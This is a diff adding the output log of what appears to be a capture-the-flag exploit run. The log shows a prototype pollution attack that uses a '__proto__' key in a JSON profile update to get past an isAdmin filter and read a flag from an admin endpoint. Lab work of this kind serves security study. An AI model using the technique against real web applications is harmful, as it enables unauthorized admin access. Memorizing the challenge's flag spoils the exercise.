@@ -1,0 +1,10 @@
+[*] Baseline: admin endpoint refuses
+    /api/admin: {"error":"admins only"}
+[*] Normal profile update merges our JSON into the session object
+    profile: {"profile":{"name":"player"}}
+[*] Setting isAdmin directly is filtered
+    isAdmin:true: {"error":"isAdmin cannot be set by users"}
+[*] Pollute the prototype instead. JSON.parse keeps '__proto__' as a normal key
+    profile: {"profile":{"name":"player"}}
+    /api/admin: {"flag":"FLAG{proto_poisoned_every_object}"}
+[+] FLAG: FLAG{proto_poisoned_every_object}
